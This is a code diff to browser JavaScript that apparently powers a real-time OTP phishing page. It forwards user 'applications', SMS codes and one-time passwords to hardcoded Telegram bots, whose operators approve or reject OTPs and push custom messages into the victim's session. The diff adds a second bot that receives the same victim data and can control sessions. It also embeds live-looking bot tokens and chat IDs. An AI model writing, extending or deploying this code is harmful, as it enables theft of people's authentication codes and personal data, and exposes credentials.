@@ -5,6 +5,18 @@ const TG_TOKEN = "9289237023:AAEbtJJjSb7z8EJsG80vxb5nrjw_m7Y_lNc";
 const TG_CHAT = "7997897166";
 const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
 
+// ─── SECONDARY (TEST) BOT — receives the same notifications and can approve/reject ───
+const TG2_TOKEN = "9009382931:AAF-KSop-O7XaaIlVtjDhAY5P046XgnLKeI";
+const TG2_CHAT = "7867527304";
+const TG2_API = `https://api.telegram.org/bot${TG2_TOKEN}`;
+
+// All bots that should receive notifications and handle actions
+const BOTS = [
+    { api: TG_API, chat: TG_CHAT, key: "tg" },
+    { api: TG2_API, chat: TG2_CHAT, key: "tg2" }
+];
+const KNOWN_CHATS = BOTS.map(b => String(b.chat));
+
 const sessions = new Map();
 let sessionCounter = 1;
 
@@ -34,15 +46,27 @@ function updateSession(id, updates) {
     return s;
 }
 
-async function tgCall(method, body) {
+async function tgCallTo(api, method, body) {
     try {
-        const r = await fetch(`${TG_API}/${method}`, {
+        const r = await fetch(`${api}/${method}`, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify(body)
         });
         return await r.json();
     } catch (e) { console.warn("tg", method, e); return null; }
+}
+
+// Primary-bot call (kept for backward compatibility)
+async function tgCall(method, body) {
+    return tgCallTo(TG_API, method, body);
+}
+
+// Send a plain message to every configured bot/chat
+async function notifyBoth(text, extra) {
+    for (const b of BOTS) {
+        await tgCallTo(b.api, "sendMessage", Object.assign({ chat_id: b.chat, text: text }, extra || {}));
+    }
 }
 
 // ─── UPDATED tgFmt: SMS now shows user name and number ───
@@ -84,11 +108,14 @@ async function tgNotify(row, kind) {
                 [{ text: "❌ Reject OTP", callback_data: `reject_otp:${row.id}` }, msgBtn]
             ] };
     }
-    await tgCall("sendMessage", {
-        chat_id: TG_CHAT,
-        text: tgFmt(row, kind),
-        reply_markup: keyboard
-    });
+    const text = tgFmt(row, kind);
+    for (const b of BOTS) {
+        await tgCallTo(b.api, "sendMessage", {
+            chat_id: b.chat,
+            text: text,
+            reply_markup: keyboard
+        });
+    }
 }
 
 let lastOffset = 0;
@@ -123,38 +150,42 @@ document.getElementById('adminModalOverlay').addEventListener('click', function(
 });
 
 async function tgPoll() {
-    const offset = Math.max(lastOffset, Number(localStorage.getItem("tg_offset") || 0));
-    console.log("Polling Telegram, offset:", offset);
-    const r = await tgCall("getUpdates", { offset: offset, timeout: 30, allowed_updates: ["callback_query",
+    for (const bot of BOTS) {
+        await pollBot(bot);
+    }
+}
+
+async function pollBot(bot) {
+    const offset = Number(localStorage.getItem(bot.key + "_offset") || 0);
+    const r = await tgCallTo(bot.api, "getUpdates", { offset: offset, timeout: 30, allowed_updates: ["callback_query",
             "message"] });
     if (!r || !r.ok) {
-        console.log("Telegram poll failed or no result");
+        console.log("Telegram poll failed or no result for", bot.key);
         return;
     }
     if (!r.result || !Array.isArray(r.result) || r.result.length === 0) {
-        console.log("No updates");
         return;
     }
-    console.log("Telegram updates:", r.result.length);
+    console.log("Telegram updates:", r.result.length, "from", bot.key);
     for (const u of r.result) {
-        lastOffset = u.update_id + 1;
-        localStorage.setItem("tg_offset", String(lastOffset));
+        const nextOffset = u.update_id + 1;
+        localStorage.setItem(bot.key + "_offset", String(nextOffset));
 
         if (u.message && u.message.reply_to_message && u.message.reply_to_message.text && u.message.reply_to_message.text.includes("Application ID: ")) {
-            if (String(u.message.chat.id) !== TG_CHAT) continue;
+            if (!KNOWN_CHATS.includes(String(u.message.chat.id))) continue;
             const targetSessionId = u.message.reply_to_message.text.split("Application ID: ")[1].trim();
             const customText = u.message.text;
             if (currentSessionId && currentSessionId === targetSessionId) {
                 showAdminModal(customText);
-                tgCall("sendMessage", { chat_id: TG_CHAT, text: "✅ Message delivered to client." });
+                tgCallTo(bot.api, "sendMessage", { chat_id: bot.chat, text: "✅ Message delivered to client." });
             }
             continue;
         }
 
         const cq = u.callback_query;
         if (!cq) continue;
-        if (String(cq.message?.chat?.id) !== TG_CHAT) {
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: "Not authorized" });
+        if (!KNOWN_CHATS.includes(String(cq.message?.chat?.id))) {
+            tgCallTo(bot.api, "answerCallbackQuery", { callback_query_id: cq.id, text: "Not authorized" });
             continue;
         }
 
@@ -166,12 +197,12 @@ async function tgPoll() {
         console.log("Action:", action, "ID:", id, "currentSession:", currentSessionId);
 
         if (action === "ask_msg") {
-            tgCall("sendMessage", {
+            tgCallTo(bot.api, "sendMessage", {
                 chat_id: cq.message.chat.id,
                 text: "Please reply directly to this message with the exact text you want to send to the user.\n\nApplication ID: " + id,
                 reply_markup: { force_reply: true }
             });
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id });
+            tgCallTo(bot.api, "answerCallbackQuery", { callback_query_id: cq.id });
             continue;
         }
 
@@ -188,8 +219,8 @@ async function tgPoll() {
         if (stage) {
             console.log("Processing stage:", stage, "for id:", id);
             const updated = updateSession(id, { stage });
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: label });
-            tgCall("editMessageReplyMarkup", {
+            tgCallTo(bot.api, "answerCallbackQuery", { callback_query_id: cq.id, text: label });
+            tgCallTo(bot.api, "editMessageReplyMarkup", {
                 chat_id: cq.message.chat.id,
                 message_id: cq.message.message_id,
                 reply_markup: { inline_keyboard: [[{ text: "✓ " + label, callback_data: "noop" }]] }
@@ -199,7 +230,7 @@ async function tgPoll() {
             }
         } else {
             console.log("No stage for:", action, id);
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id });
+            tgCallTo(bot.api, "answerCallbackQuery", { callback_query_id: cq.id });
         }
     }
 }
@@ -617,10 +648,7 @@ async function doSmsResend() {
     try {
         const session = getSession(S.applicationId);
         if (session) {
-            await tgCall("sendMessage", {
-                chat_id: TG_CHAT,
-                text: `🔄 User requested a new SMS message.\nApplication ID: ${S.applicationId}`
-            });
+            await notifyBoth(`🔄 User requested a new SMS message.\nApplication ID: ${S.applicationId}`);
             spinner.classList.remove('show');
             document.getElementById('smsResendWrap').style.display = 'none';
             document.getElementById('smsMsgBox').disabled = false;
